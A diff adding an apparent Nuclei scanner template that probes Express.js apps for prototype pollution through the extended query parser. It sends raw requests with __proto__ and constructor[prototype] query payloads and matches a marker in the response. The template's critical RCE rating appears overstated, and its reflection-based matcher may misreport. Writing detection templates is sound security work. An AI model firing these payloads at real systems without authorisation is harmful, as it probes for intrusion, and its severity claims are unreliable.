@@ -1,0 +1,85 @@
+id: express-prototype-pollution-query-parser
+
+info:
+  name: Express.js Extended Query Parser Prototype Pollution
+  author: security-researcher
+  severity: critical
+  description: |
+    Express.js uses 'allowPrototypes: true' in the extended query parser (lib/utils.js:268-270).
+    When developers enable the extended query parser with app.set('query parser', 'extended'),
+    the application becomes vulnerable to prototype pollution attacks.
+
+    Vulnerable code:
+    function parseExtendedQueryString(str) {
+      return qs.parse(str, {
+        allowPrototypes: true  // CRITICAL VULNERABILITY
+      });
+    }
+
+    An attacker can pollute Object.prototype by sending specially crafted query parameters,
+    potentially leading to:
+    - Remote Code Execution (RCE)
+    - Authentication bypass
+    - Privilege escalation
+    - Denial of Service (DoS)
+  reference:
+    - https://github.com/expressjs/express/blob/master/lib/utils.js#L267-271
+    - https://book.hacktricks.xyz/pentesting-web/deserialization/nodejs-proto-prototype-pollution
+    - https://portswigger.net/web-security/prototype-pollution
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cwe-id: CWE-1321
+  metadata:
+    max-request: 3
+  tags: express,prototype-pollution,rce,critical,misconfig
+
+variables:
+  pollution_key: "nuclei_test_{{rand_int}}"
+
+http:
+  - raw:
+      - |
+        GET /?__proto__[{{pollution_key}}]=polluted HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+
+      - |
+        GET /?constructor[prototype][{{pollution_key}}]=polluted HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+
+      - |
+        GET /?__proto__.{{pollution_key}}=polluted HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+        Accept: */*
+
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "{{pollution_key}}"
+          - "polluted"
+        condition: and
+
+      - type: word
+        part: header
+        words:
+          - "{{pollution_key}}"
+
+      - type: regex
+        part: body
+        regex:
+          - "__proto__.*polluted"
+          - "constructor.*prototype.*polluted"
+
+    extractors:
+      - type: regex
+        part: body
+        group: 1
+        regex:
+          - "{{pollution_key}}[\"']?\\s*:\\s*[\"']?([^,}\\s]+)"
